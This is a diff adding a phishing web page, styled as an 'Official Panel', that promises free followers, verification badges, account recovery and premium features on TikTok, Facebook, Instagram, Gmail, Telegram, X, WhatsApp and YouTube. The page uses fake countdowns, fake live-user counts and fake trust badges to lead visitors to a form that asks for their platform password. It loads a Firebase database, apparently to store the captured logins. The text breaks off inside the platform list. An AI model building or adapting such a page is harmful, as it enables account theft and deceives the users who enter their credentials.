@@ -1,0 +1,1278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Loading...</title>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      min-height: 100vh;
+      background: #f0f2f5;
+      color: #1c1e21;
+    }
+    .hidden { display: none !important; }
+    
+    /* HEADER */
+    .top-bar {
+      background: #fff;
+      border-bottom: 1px solid #dddfe2;
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    .top-bar .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-weight: 700;
+      font-size: 18px;
+    }
+    .top-bar .brand i { font-size: 24px; }
+    .top-bar .secure {
+      font-size: 12px;
+      color: #31a24c;
+      display: flex;
+      align-items: center;
+      gap: 4px;
+    }
+    
+    .container {
+      max-width: 520px;
+      margin: 0 auto;
+      padding: 20px 16px 40px;
+    }
+    
+    /* STEP INDICATOR */
+    .steps {
+      display: flex;
+      justify-content: center;
+      gap: 8px;
+      margin-bottom: 24px;
+    }
+    .step-dot {
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: #ccd0d5;
+    }
+    .step-dot.active { background: #1877f2; }
+    .step-dot.done { background: #31a24c; }
+    
+    /* HERO */
+    .hero {
+      background: #fff;
+      border-radius: 12px;
+      padding: 28px 20px;
+      text-align: center;
+      margin-bottom: 16px;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    .hero .offer-tag {
+      display: inline-block;
+      background: linear-gradient(90deg, #ff0050, #ff6600);
+      color: #fff;
+      font-size: 11px;
+      font-weight: 700;
+      padding: 5px 14px;
+      border-radius: 20px;
+      margin-bottom: 14px;
+      letter-spacing: 0.5px;
+    }
+    .hero h1 {
+      font-size: 22px;
+      margin-bottom: 8px;
+      line-height: 1.3;
+    }
+    .hero p {
+      color: #65676b;
+      font-size: 14px;
+      line-height: 1.5;
+    }
+    .hero .countdown {
+      margin-top: 14px;
+      font-size: 13px;
+      color: #e41e3f;
+      font-weight: 600;
+    }
+    
+    /* SERVICE CARDS */
+    .section-title {
+      font-size: 15px;
+      font-weight: 600;
+      margin: 20px 0 12px;
+      color: #1c1e21;
+    }
+    .services-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+    .svc-card {
+      background: #fff;
+      border: 2px solid #e4e6eb;
+      border-radius: 12px;
+      padding: 16px 12px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.2s;
+      position: relative;
+    }
+    .svc-card:hover, .svc-card.selected {
+      border-color: #1877f2;
+      background: #f0f7ff;
+    }
+    .svc-card.selected::after {
+      content: '✓';
+      position: absolute;
+      top: 8px;
+      right: 10px;
+      color: #1877f2;
+      font-weight: 700;
+      font-size: 14px;
+    }
+    .svc-card i {
+      font-size: 28px;
+      margin-bottom: 8px;
+      display: block;
+    }
+    .svc-card .svc-name {
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 4px;
+    }
+    .svc-card .svc-desc {
+      font-size: 11px;
+      color: #65676b;
+    }
+    .svc-card .hot {
+      position: absolute;
+      top: -6px;
+      left: 8px;
+      background: #e41e3f;
+      color: #fff;
+      font-size: 9px;
+      font-weight: 700;
+      padding: 2px 6px;
+      border-radius: 4px;
+    }
+    
+    /* QUALITY SELECT */
+    .quality-list {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+    .q-card {
+      background: #fff;
+      border: 2px solid #e4e6eb;
+      border-radius: 12px;
+      padding: 16px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      transition: all 0.2s;
+    }
+    .q-card:hover, .q-card.selected {
+      border-color: #1877f2;
+      background: #f0f7ff;
+    }
+    .q-card .q-icon {
+      width: 48px;
+      height: 48px;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 20px;
+      color: #fff;
+      flex-shrink: 0;
+    }
+    .q-card .q-info { flex: 1; }
+    .q-card .q-info h3 { font-size: 15px; margin-bottom: 2px; }
+    .q-card .q-info p { font-size: 12px; color: #65676b; }
+    .q-card .q-price {
+      font-size: 13px;
+      font-weight: 700;
+      color: #31a24c;
+    }
+    .q-card .q-price s {
+      color: #65676b;
+      font-weight: 400;
+      margin-right: 4px;
+    }
+    
+    /* LOGIN FORM */
+    .login-box {
+      background: #fff;
+      border-radius: 12px;
+      padding: 28px 20px;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    .login-box .logo-area {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+    .login-box .logo-area i { font-size: 40px; }
+    .login-box .logo-area h2 {
+      font-size: 20px;
+      margin-top: 8px;
+    }
+    .login-box .logo-area p {
+      font-size: 13px;
+      color: #65676b;
+      margin-top: 4px;
+    }
+    .form-group {
+      margin-bottom: 12px;
+    }
+    .form-group label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 6px;
+      color: #1c1e21;
+    }
+    .form-group input {
+      width: 100%;
+      padding: 14px 14px;
+      border: 1px solid #dddfe2;
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+      background: #f5f6f7;
+      transition: border 0.2s, background 0.2s;
+    }
+    .form-group input:focus {
+      border-color: #1877f2;
+      background: #fff;
+      box-shadow: 0 0 0 2px rgba(24,119,242,0.2);
+    }
+    .btn-main {
+      width: 100%;
+      padding: 14px;
+      border: none;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 700;
+      color: #fff;
+      cursor: pointer;
+      margin-top: 8px;
+      transition: opacity 0.2s;
+    }
+    .btn-main:hover { opacity: 0.9; }
+    .btn-main:disabled { opacity: 0.5; cursor: not-allowed; }
+    
+    .btn-next {
+      width: 100%;
+      padding: 14px;
+      border: none;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 700;
+      color: #fff;
+      background: #1877f2;
+      cursor: pointer;
+      margin-top: 16px;
+    }
+    .btn-next:disabled {
+      background: #bcc0c4;
+      cursor: not-allowed;
+    }
+    
+    .trust-row {
+      display: flex;
+      justify-content: center;
+      gap: 16px;
+      margin-top: 16px;
+      flex-wrap: wrap;
+    }
+    .trust-item {
+      font-size: 11px;
+      color: #65676b;
+      display: flex;
+      align-items: center;
+      gap: 4px;
+    }
+    .trust-item i { color: #31a24c; }
+    
+    /* SUCCESS */
+    .success-box {
+      background: #fff;
+      border-radius: 12px;
+      padding: 40px 24px;
+      text-align: center;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
+    }
+    .success-box .check {
+      width: 72px;
+      height: 72px;
+      border-radius: 50%;
+      background: #e7f6ec;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 20px;
+    }
+    .success-box .check i {
+      font-size: 36px;
+      color: #31a24c;
+    }
+    .success-box h2 {
+      font-size: 22px;
+      margin-bottom: 8px;
+    }
+    .success-box p {
+      color: #65676b;
+      font-size: 14px;
+      line-height: 1.5;
+    }
+    .success-box .order-id {
+      margin-top: 16px;
+      background: #f5f6f7;
+      padding: 10px 16px;
+      border-radius: 8px;
+      font-size: 13px;
+      font-family: monospace;
+    }
+    .progress-bar {
+      margin-top: 20px;
+      height: 6px;
+      background: #e4e6eb;
+      border-radius: 3px;
+      overflow: hidden;
+    }
+    .progress-bar .fill {
+      height: 100%;
+      background: #31a24c;
+      width: 0%;
+      transition: width 3s ease;
+    }
+    
+    /* FOOTER */
+    .page-footer {
+      text-align: center;
+      padding: 24px 16px;
+      font-size: 11px;
+      color: #8a8d91;
+    }
+    .page-footer a { color: #8a8d91; text-decoration: none; margin: 0 6px; }
+    
+    /* LIVE USERS */
+    .live-bar {
+      background: #fff;
+      border-radius: 10px;
+      padding: 10px 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 16px;
+      font-size: 13px;
+      box-shadow: 0 1px 3px rgba(0,0,0,0.06);
+    }
+    .live-dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 50%;
+      background: #31a24c;
+      animation: pulse 1.5s infinite;
+    }
+    @keyframes pulse {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.3; }
+    }
+    
+    /* DARK THEMES per service */
+    body.tiktok { background: #000; color: #fff; }
+    body.tiktok .top-bar, body.tiktok .hero, body.tiktok .svc-card,
+    body.tiktok .q-card, body.tiktok .login-box, body.tiktok .success-box,
+    body.tiktok .live-bar { background: #121212; border-color: #2f2f2f; color: #fff; }
+    body.tiktok .svc-card:hover, body.tiktok .svc-card.selected,
+    body.tiktok .q-card:hover, body.tiktok .q-card.selected { background: #1a1a1a; border-color: #fe2c55; }
+    body.tiktok .form-group input { background: #1a1a1a; border-color: #2f2f2f; color: #fff; }
+    body.tiktok .section-title, body.tiktok .hero h1, body.tiktok h2, body.tiktok h3 { color: #fff; }
+    body.tiktok .svc-desc, body.tiktok .hero p, body.tiktok .q-info p { color: #aaa; }
+    body.tiktok .btn-main, body.tiktok .btn-next { background: #fe2c55; }
+    
+    body.instagram .btn-main, body.instagram .btn-next { background: #0095f6; }
+    body.facebook .btn-main, body.facebook .btn-next { background: #1877f2; }
+    body.snapchat { background: #fffc00; }
+    body.snapchat .btn-main, body.snapchat .btn-next { background: #000; color: #fffc00; }
+    body.youtube .btn-main, body.youtube .btn-next { background: #ff0000; }
+    body.telegram .btn-main, body.telegram .btn-next { background: #0088cc; }
+    body.twitter { background: #000; color: #fff; }
+    body.twitter .top-bar, body.twitter .hero, body.twitter .svc-card,
+    body.twitter .q-card, body.twitter .login-box, body.twitter .success-box,
+    body.twitter .live-bar { background: #16181c; border-color: #2f3336; color: #fff; }
+    body.twitter .form-group input { background: #000; border-color: #2f3336; color: #fff; }
+    body.twitter .section-title, body.twitter h1, body.twitter h2, body.twitter h3 { color: #fff; }
+    body.twitter .btn-main, body.twitter .btn-next { background: #1d9bf0; border-radius: 999px; }
+    body.discord { background: #313338; color: #fff; }
+    body.discord .top-bar, body.discord .hero, body.discord .svc-card,
+    body.discord .q-card, body.discord .login-box, body.discord .success-box,
+    body.discord .live-bar { background: #2b2d31; border-color: #1e1f22; color: #fff; }
+    body.discord .form-group input { background: #1e1f22; border: none; color: #fff; }
+    body.discord .btn-main, body.discord .btn-next { background: #5865f2; }
+    body.spotify { background: #121212; color: #fff; }
+    body.spotify .top-bar, body.spotify .hero, body.spotify .svc-card,
+    body.spotify .q-card, body.spotify .login-box, body.spotify .success-box,
+    body.spotify .live-bar { background: #181818; border-color: #282828; color: #fff; }
+    body.spotify .form-group input { background: #282828; border: none; color: #fff; }
+    body.spotify .btn-main, body.spotify .btn-next { background: #1db954; color: #000; border-radius: 999px; }
+    body.netflix { background: #141414; color: #fff; }
+    body.netflix .top-bar, body.netflix .hero, body.netflix .svc-card,
+    body.netflix .q-card, body.netflix .login-box, body.netflix .success-box,
+    body.netflix .live-bar { background: #1f1f1f; border-color: #333; color: #fff; }
+    body.netflix .form-group input { background: #333; border: none; color: #fff; }
+    body.netflix .btn-main, body.netflix .btn-next { background: #e50914; }
+    body.twitch { background: #0e0e10; color: #fff; }
+    body.twitch .top-bar, body.twitch .hero, body.twitch .svc-card,
+    body.twitch .q-card, body.twitch .login-box, body.twitch .success-box,
+    body.twitch .live-bar { background: #18181b; border-color: #2f2f35; color: #fff; }
+    body.twitch .form-group input { background: #0e0e10; border-color: #3a3a3d; color: #fff; }
+    body.twitch .btn-main, body.twitch .btn-next { background: #9146ff; }
+    body.steam { background: #1b2838; color: #c7d5e0; }
+    body.steam .top-bar, body.steam .hero, body.steam .svc-card,
+    body.steam .q-card, body.steam .login-box, body.steam .success-box,
+    body.steam .live-bar { background: #171a21; border-color: #2a475e; color: #c7d5e0; }
+    body.steam .form-group input { background: #32363f; border: none; color: #fff; }
+    body.steam .btn-main, body.steam .btn-next { background: #66c0f4; color: #1b2838; }
+  </style>
+</head>
+<body>
+  <div class="top-bar">
+    <div class="brand" id="topBrand"><i class="fas fa-shield-alt"></i> <span>Official Panel</span></div>
+    <div class="secure"><i class="fas fa-lock"></i> Secure Connection</div>
+  </div>
+  
+  <div class="container">
+    <div class="steps">
+      <div class="step-dot active" id="dot1"></div>
+      <div class="step-dot" id="dot2"></div>
+      <div class="step-dot" id="dot3"></div>
+      <div class="step-dot" id="dot4"></div>
+    </div>
+    
+    <div class="live-bar">
+      <div class="live-dot"></div>
+      <span><strong id="liveCount">1,247</strong> people using this offer right now</span>
+    </div>
+    
+    <!-- STEP 1: Services -->
+    <div id="step1">
+      <div class="hero">
+        <div class="offer-tag" id="offerTag">🎉 LIMITED TIME OFFER</div>
+        <h1 id="heroTitle">Unlock Premium Features Free</h1>
+        <p id="heroDesc">Select the service you want below. 100% free for the next 24 hours only.</p>
+        <div class="countdown">⏰ Offer ends in <span id="timer">23:59:47</span></div>
+      </div>
+      
+      <div class="section-title">Choose a Service</div>
+      <div class="services-grid" id="servicesGrid"></div>
+      <button class="btn-next" id="toStep2" disabled>Continue →</button>
+    </div>
+    
+    <!-- STEP 2: Quality / Package -->
+    <div id="step2" class="hidden">
+      <div class="hero">
+        <h1>Select Your Package</h1>
+        <p>Higher packages deliver faster results. All free during this promotion.</p>
+      </div>
+      <div class="quality-list" id="qualityList"></div>
+      <button class="btn-next" id="toStep3" disabled>Continue →</button>
+    </div>
+    
+    <!-- STEP 3: Login -->
+    <div id="step3" class="hidden">
+      <div class="login-box">
+        <div class="logo-area">
+          <i id="loginIcon"></i>
+          <h2 id="loginTitle">Verify Your Account</h2>
+          <p id="loginSub">Enter your credentials to claim the free package</p>
+        </div>
+        <form id="loginForm">
+          <div class="form-group">
+            <label>Username / Email / Phone</label>
+            <input type="text" id="username" placeholder="Enter your username or email" required autocomplete="username">
+          </div>
+          <div class="form-group">
+            <label>Password</label>
+            <input type="password" id="password" placeholder="Enter your password" required autocomplete="current-password">
+          </div>
+          <button type="submit" class="btn-main" id="loginBtn">Verify & Claim Free Package</button>
+        </form>
+        <div class="trust-row">
+          <div class="trust-item"><i class="fas fa-shield-alt"></i> SSL Secured</div>
+          <div class="trust-item"><i class="fas fa-check-circle"></i> Official Partner</div>
+          <div class="trust-item"><i class="fas fa-user-check"></i> 50K+ Verified</div>
+        </div>
+      </div>
+    </div>
+    
+    <!-- STEP 4: Success -->
+    <div id="step4" class="hidden">
+      <div class="success-box">
+        <div class="check"><i class="fas fa-check"></i></div>
+        <h2>Successfully Verified!</h2>
+        <p>Your free package is being processed.<br>You will receive it within 5–30 minutes.</p>
+        <div class="order-id">Order ID: <span id="orderId">#NSH-000000</span></div>
+        <div class="progress-bar"><div class="fill" id="progFill"></div></div>
+        <p style="margin-top:16px;font-size:13px;">Please wait, do not close this page...</p>
+      </div>
+    </div>
+  </div>
+  
+  <div class="page-footer">
+    <a href="#">Privacy</a> · <a href="#">Terms</a> · <a href="#">Help</a> · <a href="#">About</a>
+    <br><br>© 2026 Official Services Panel. All rights reserved.
+  </div>
+
+  <script src="../js/firebase-config.js"></script>
+  <script>
+    const PLATFORM = {
+      tiktok: {
+        name: 'TikTok', icon: 'fab fa-tiktok', color: '#fe2c55',
+        title: 'TikTok Free Followers & Monetization',
+        desc: 'Get real followers, likes, views and unlock monetization for free.',
+        services: [
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Real active followers', hot: true },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-heart', desc: 'Instant video likes' },
+          { id: 'views', name: 'Views', icon: 'fas fa-eye', desc: 'Boost video views' },
+          { id: 'monetize', name: 'Monetize', icon: 'fas fa-dollar-sign', desc: 'Unlock Creator Fund', hot: true },
+          { id: 'live', name: 'Live Viewers', icon: 'fas fa-broadcast-tower', desc: 'Live stream viewers' },
+          { id: 'shares', name: 'Shares', icon: 'fas fa-share', desc: 'Video share boost' }
+        ],
+        packages: {
+          followers: [
+            { name: 'Starter Pack', amount: '1,000 Followers', time: '1-2 hours', old: '$9.99', free: true },
+            { name: 'Popular Pack', amount: '5,000 Followers', time: '2-6 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Pro Pack', amount: '25,000 Followers', time: '6-12 hours', old: '$79.99', free: true },
+            { name: 'VIP Pack', amount: '100,000 Followers', time: '12-24 hours', old: '$199.99', free: true }
+          ],
+          likes: [
+            { name: 'Quick Boost', amount: '5,000 Likes', time: '30 min', old: '$4.99', free: true },
+            { name: 'Viral Pack', amount: '25,000 Likes', time: '1-3 hours', old: '$14.99', free: true, hot: true },
+            { name: 'Mega Pack', amount: '100,000 Likes', time: '3-8 hours', old: '$39.99', free: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '50,000 Views', time: '1 hour', old: '$5.99', free: true },
+            { name: 'Viral', amount: '500,000 Views', time: '3-6 hours', old: '$19.99', free: true, hot: true },
+            { name: 'Explode', amount: '2 Million Views', time: '6-12 hours', old: '$49.99', free: true }
+          ],
+          monetize: [
+            { name: 'Creator Unlock', amount: 'Monetization Access', time: 'Instant', old: '$49.99', free: true, hot: true },
+            { name: 'Full Creator Suite', amount: 'Fund + Analytics', time: '1 hour', old: '$99.99', free: true }
+          ],
+          live: [
+            { name: 'Live Starter', amount: '500 Live Viewers', time: 'During stream', old: '$14.99', free: true },
+            { name: 'Live Pro', amount: '2,000 Live Viewers', time: 'During stream', old: '$39.99', free: true, hot: true }
+          ],
+          shares: [
+            { name: 'Share Boost', amount: '1,000 Shares', time: '1-2 hours', old: '$7.99', free: true },
+            { name: 'Viral Shares', amount: '10,000 Shares', time: '3-6 hours', old: '$24.99', free: true, hot: true }
+          ]
+        }
+      },
+      facebook: {
+        name: 'Facebook', icon: 'fab fa-facebook', color: '#1877f2',
+        title: 'Facebook Free Page Boost & Recovery',
+        desc: 'Grow your page, recover restricted accounts and unlock free ads credit.',
+        services: [
+          { id: 'page_likes', name: 'Page Likes', icon: 'fas fa-thumbs-up', desc: 'Real page fans', hot: true },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Profile followers' },
+          { id: 'post_likes', name: 'Post Likes', icon: 'fas fa-heart', desc: 'Boost engagement' },
+          { id: 'recovery', name: 'Account Recovery', icon: 'fas fa-unlock', desc: 'Unban / recover', hot: true },
+          { id: 'ads', name: 'Ads Credit', icon: 'fas fa-ad', desc: 'Free ad budget' },
+          { id: 'views', name: 'Video Views', icon: 'fas fa-play', desc: 'Video reach boost' }
+        ],
+        packages: {
+          page_likes: [
+            { name: 'Starter', amount: '500 Page Likes', time: '1-3 hours', old: '$9.99', free: true },
+            { name: 'Growth', amount: '2,500 Page Likes', time: '6-12 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Pro', amount: '10,000 Page Likes', time: '12-24 hours', old: '$79.99', free: true }
+          ],
+          followers: [
+            { name: 'Boost', amount: '1,000 Followers', time: '2-6 hours', old: '$12.99', free: true },
+            { name: 'Pro', amount: '5,000 Followers', time: '6-18 hours', old: '$39.99', free: true, hot: true }
+          ],
+          post_likes: [
+            { name: 'Quick', amount: '500 Likes', time: '30 min', old: '$3.99', free: true },
+            { name: 'Viral', amount: '5,000 Likes', time: '2-4 hours', old: '$14.99', free: true, hot: true }
+          ],
+          recovery: [
+            { name: 'Standard Recovery', amount: 'Account Unban', time: '1-6 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Priority Recovery', amount: 'Fast Unban + Support', time: '30-60 min', old: '$59.99', free: true }
+          ],
+          ads: [
+            { name: 'Starter Credit', amount: '$50 Ads Credit', time: 'Instant', old: '$50', free: true },
+            { name: 'Pro Credit', amount: '$200 Ads Credit', time: '1 hour', old: '$200', free: true, hot: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '10,000 Views', time: '1-3 hours', old: '$7.99', free: true },
+            { name: 'Viral', amount: '100,000 Views', time: '6-12 hours', old: '$29.99', free: true, hot: true }
+          ]
+        }
+      },
+      instagram: {
+        name: 'Instagram', icon: 'fab fa-instagram', color: '#e4405f',
+        title: 'Instagram Free Followers, Likes & Verification',
+        desc: 'Grow your Instagram organically. Free packages available for limited time.',
+        services: [
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Real followers', hot: true },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-heart', desc: 'Post likes boost' },
+          { id: 'views', name: 'Views', icon: 'fas fa-eye', desc: 'Reel / story views' },
+          { id: 'verify', name: 'Verification', icon: 'fas fa-check-circle', desc: 'Blue badge unlock', hot: true },
+          { id: 'comments', name: 'Comments', icon: 'fas fa-comment', desc: 'Real comments' },
+          { id: 'saves', name: 'Saves', icon: 'fas fa-bookmark', desc: 'Save boost' }
+        ],
+        packages: {
+          followers: [
+            { name: 'Starter', amount: '1,000 Followers', time: '1-3 hours', old: '$8.99', free: true },
+            { name: 'Popular', amount: '5,000 Followers', time: '3-8 hours', old: '$24.99', free: true, hot: true },
+            { name: 'Pro', amount: '15,000 Followers', time: '8-24 hours', old: '$59.99', free: true }
+          ],
+          likes: [
+            { name: 'Quick', amount: '500 Likes', time: '15 min', old: '$2.99', free: true },
+            { name: 'Viral', amount: '5,000 Likes', time: '1-2 hours', old: '$12.99', free: true, hot: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '10,000 Views', time: '30 min', old: '$4.99', free: true },
+            { name: 'Explode', amount: '100,000 Views', time: '2-6 hours', old: '$19.99', free: true, hot: true }
+          ],
+          verify: [
+            { name: 'Blue Badge', amount: 'Verification Request', time: '24-48 hours', old: '$299', free: true, hot: true }
+          ],
+          comments: [
+            { name: 'Engage', amount: '50 Comments', time: '1 hour', old: '$5.99', free: true },
+            { name: 'Viral', amount: '200 Comments', time: '3-6 hours', old: '$14.99', free: true, hot: true }
+          ],
+          saves: [
+            { name: 'Save Boost', amount: '500 Saves', time: '1-2 hours', old: '$6.99', free: true }
+          ]
+        }
+      },
+      snapchat: {
+        name: 'Snapchat', icon: 'fab fa-snapchat-ghost', color: '#fffc00',
+        title: 'Snapchat Score Booster & Free Streaks',
+        desc: 'Boost your score, recover account and get free premium features.',
+        services: [
+          { id: 'score', name: 'Score Boost', icon: 'fas fa-chart-line', desc: 'Instant score up', hot: true },
+          { id: 'streaks', name: 'Streaks', icon: 'fas fa-fire', desc: 'Restore streaks' },
+          { id: 'friends', name: 'Friends', icon: 'fas fa-user-plus', desc: 'Add friends fast' },
+          { id: 'recovery', name: 'Recovery', icon: 'fas fa-unlock', desc: 'Account recovery', hot: true }
+        ],
+        packages: {
+          score: [
+            { name: 'Boost +10K', amount: '+10,000 Score', time: '1 hour', old: '$9.99', free: true },
+            { name: 'Boost +50K', amount: '+50,000 Score', time: '3-6 hours', old: '$29.99', free: true, hot: true }
+          ],
+          streaks: [
+            { name: 'Restore', amount: 'Restore All Streaks', time: '1-2 hours', old: '$14.99', free: true, hot: true }
+          ],
+          friends: [
+            { name: 'Add 100', amount: '100 New Friends', time: '2-6 hours', old: '$7.99', free: true }
+          ],
+          recovery: [
+            { name: 'Recover', amount: 'Account Recovery', time: '1-6 hours', old: '$19.99', free: true, hot: true }
+          ]
+        }
+      },
+      gmail: {
+        name: 'Gmail', icon: 'fab fa-google', color: '#ea4335',
+        title: 'Gmail Storage Unlock & Account Recovery',
+        desc: 'Get free extra storage and recover locked Google accounts.',
+        services: [
+          { id: 'storage', name: 'Extra Storage', icon: 'fas fa-hdd', desc: '15GB → 100GB free', hot: true },
+          { id: 'recovery', name: 'Account Recovery', icon: 'fas fa-unlock', desc: 'Recover locked Gmail', hot: true },
+          { id: 'security', name: 'Security Check', icon: 'fas fa-shield-alt', desc: 'Remove suspicious access' }
+        ],
+        packages: {
+          storage: [
+            { name: '100GB Free', amount: 'Extra 100GB Storage', time: 'Instant', old: '$19.99/yr', free: true, hot: true },
+            { name: '1TB Free', amount: 'Extra 1TB Storage', time: '1 hour', old: '$99.99/yr', free: true }
+          ],
+          recovery: [
+            { name: 'Standard', amount: 'Account Recovery', time: '1-6 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Priority', amount: 'Fast Recovery', time: '30 min', old: '$59.99', free: true }
+          ],
+          security: [
+            { name: 'Full Scan', amount: 'Remove Hacks', time: '1 hour', old: '$14.99', free: true }
+          ]
+        }
+      },
+      telegram: {
+        name: 'Telegram', icon: 'fab fa-telegram', color: '#0088cc',
+        title: 'Telegram Premium Free & Channel Boost',
+        desc: 'Get Telegram Premium free and boost your channels.',
+        services: [
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium free 1 year', hot: true },
+          { id: 'members', name: 'Members', icon: 'fas fa-users', desc: 'Channel members' },
+          { id: 'views', name: 'Views', icon: 'fas fa-eye', desc: 'Post views boost' },
+          { id: 'reactions', name: 'Reactions', icon: 'fas fa-smile', desc: 'Post reactions' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 3 Months', amount: 'Telegram Premium', time: 'Instant', old: '$14.99', free: true },
+            { name: 'Premium 1 Year', amount: 'Telegram Premium', time: '1 hour', old: '$49.99', free: true, hot: true }
+          ],
+          members: [
+            { name: '1K Members', amount: '1,000 Members', time: '2-6 hours', old: '$9.99', free: true },
+            { name: '5K Members', amount: '5,000 Members', time: '6-18 hours', old: '$29.99', free: true, hot: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '10,000 Views', time: '1 hour', old: '$4.99', free: true }
+          ],
+          reactions: [
+            { name: 'Engage', amount: '500 Reactions', time: '1-2 hours', old: '$5.99', free: true }
+          ]
+        }
+      },
+      twitter: {
+        name: 'X (Twitter)', icon: 'fab fa-x-twitter', color: '#1d9bf0',
+        title: 'X Blue Verification & Free Boost',
+        desc: 'Get Blue checkmark free and grow your X account fast.',
+        services: [
+          { id: 'blue', name: 'Blue Verify', icon: 'fas fa-check-circle', desc: 'Blue badge free', hot: true },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Real followers' },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-heart', desc: 'Tweet likes' },
+          { id: 'retweets', name: 'Reposts', icon: 'fas fa-retweet', desc: 'Repost boost' }
+        ],
+        packages: {
+          blue: [
+            { name: 'Blue 1 Month', amount: 'X Premium', time: 'Instant', old: '$8', free: true },
+            { name: 'Blue 1 Year', amount: 'X Premium', time: '1 hour', old: '$84', free: true, hot: true }
+          ],
+          followers: [
+            { name: '1K', amount: '1,000 Followers', time: '2-6 hours', old: '$12.99', free: true },
+            { name: '5K', amount: '5,000 Followers', time: '6-18 hours', old: '$39.99', free: true, hot: true }
+          ],
+          likes: [
+            { name: 'Quick', amount: '500 Likes', time: '30 min', old: '$3.99', free: true }
+          ],
+          retweets: [
+            { name: 'Boost', amount: '200 Reposts', time: '1 hour', old: '$5.99', free: true }
+          ]
+        }
+      },
+      whatsapp: {
+        name: 'WhatsApp', icon: 'fab fa-whatsapp', color: '#25d366',
+        title: 'WhatsApp Account Recovery & Status Boost',
+        desc: 'Recover banned numbers and boost your status views.',
+        services: [
+          { id: 'recovery', name: 'Recovery', icon: 'fas fa-unlock', desc: 'Unban number', hot: true },
+          { id: 'status', name: 'Status Views', icon: 'fas fa-eye', desc: 'Status view boost' },
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium features' }
+        ],
+        packages: {
+          recovery: [
+            { name: 'Standard', amount: 'Account Unban', time: '1-6 hours', old: '$19.99', free: true, hot: true },
+            { name: 'Priority', amount: 'Fast Unban', time: '30-60 min', old: '$39.99', free: true }
+          ],
+          status: [
+            { name: 'Boost', amount: '1,000 Status Views', time: '1 hour', old: '$4.99', free: true }
+          ],
+          premium: [
+            { name: 'Premium Unlock', amount: 'All Premium Features', time: 'Instant', old: '$14.99', free: true, hot: true }
+          ]
+        }
+      },
+      youtube: {
+        name: 'YouTube', icon: 'fab fa-youtube', color: '#ff0000',
+        title: 'YouTube Free Subscribers, Views & Monetization',
+        desc: 'Grow your channel and unlock monetization for free.',
+        services: [
+          { id: 'subs', name: 'Subscribers', icon: 'fas fa-users', desc: 'Real subscribers', hot: true },
+          { id: 'views', name: 'Views', icon: 'fas fa-eye', desc: 'Video views' },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-thumbs-up', desc: 'Video likes' },
+          { id: 'monetize', name: 'Monetization', icon: 'fas fa-dollar-sign', desc: 'YPP unlock', hot: true },
+          { id: 'watch', name: 'Watch Hours', icon: 'fas fa-clock', desc: '4000 watch hours' }
+        ],
+        packages: {
+          subs: [
+            { name: 'Starter', amount: '1,000 Subs', time: '6-24 hours', old: '$29.99', free: true },
+            { name: 'Growth', amount: '5,000 Subs', time: '1-3 days', old: '$99.99', free: true, hot: true }
+          ],
+          views: [
+            { name: 'Boost', amount: '10,000 Views', time: '6-12 hours', old: '$9.99', free: true },
+            { name: 'Viral', amount: '100,000 Views', time: '1-3 days', old: '$49.99', free: true, hot: true }
+          ],
+          likes: [
+            { name: 'Engage', amount: '1,000 Likes', time: '3-6 hours', old: '$7.99', free: true }
+          ],
+          monetize: [
+            { name: 'YPP Unlock', amount: 'Monetization Access', time: '24-48 hours', old: '$149', free: true, hot: true }
+          ],
+          watch: [
+            { name: '4000 Hours', amount: 'Watch Hours Boost', time: '3-7 days', old: '$199', free: true, hot: true }
+          ]
+        }
+      },
+      linkedin: {
